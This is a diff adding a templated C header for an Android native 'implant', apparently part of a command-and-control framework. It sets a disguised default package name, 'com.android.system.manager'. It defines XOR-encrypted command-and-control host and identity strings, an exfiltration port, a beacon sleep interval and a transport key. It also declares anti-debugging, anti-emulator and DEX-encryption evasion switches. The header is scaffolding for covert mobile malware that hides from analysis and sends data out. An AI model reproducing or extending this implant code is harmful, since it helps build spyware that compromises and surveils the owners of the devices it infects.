@@ -1,0 +1,48 @@
+{% set jni_pkg = (config.android.package | default('com.android.system.manager')).replace('.', '_') %}
+#ifndef _IMPLANT_H
+#define _IMPLANT_H
+
+#include <jni.h>
+#include <stdint.h>
+
+/* ── Compile-time encrypted config ── */
+
+#define STR_XOR_KEY  0x{{ '%02x' % config._str_xor_key }}
+
+static const uint8_t ENC_HOST[] = { {{ config._enc_host }} };
+#define ENC_HOST_LEN {{ config._enc_host_len }}
+
+static const uint8_t ENC_USERNAME[] = { {{ config._enc_username }} };
+#define ENC_USERNAME_LEN 7
+
+static const uint8_t ENC_OSTYPE[] = { {{ config._enc_ostype }} };
+#define ENC_OSTYPE_LEN 7
+
+#define CFG_PORT     {{ config.c2_exfil_port | default(4445) }}
+#define CFG_SLEEP_MS {{ config.sleep_interval | default(5000) }}
+
+static const uint8_t TRANSPORT_KEY[] = {
+    {{ config._transport_key_c }}
+};
+#define TRANSPORT_KEY_LEN {{ config._transport_key_len }}
+
+/* ── Anti-debug config ── */
+{% if config.android.get('anti_debug', true) is sameas true %}
+#define ANTI_DEBUG_ENABLED 1
+{% else %}
+#define ANTI_DEBUG_ENABLED 0
+{% endif %}
+
+/* ── DEX encryption config ── */
+{% if config.android.get('dex_encrypt', false) is sameas true %}
+#define DEX_ENCRYPT_ENABLED 1
+{% else %}
+#define DEX_ENCRYPT_ENABLED 0
+{% endif %}
+
+/* ── Function declarations ── */
+char *str_decrypt(const uint8_t *enc, int len);
+int   anti_debug_check(void);
+int   anti_emulator_check(JNIEnv *env);
+
+#endif
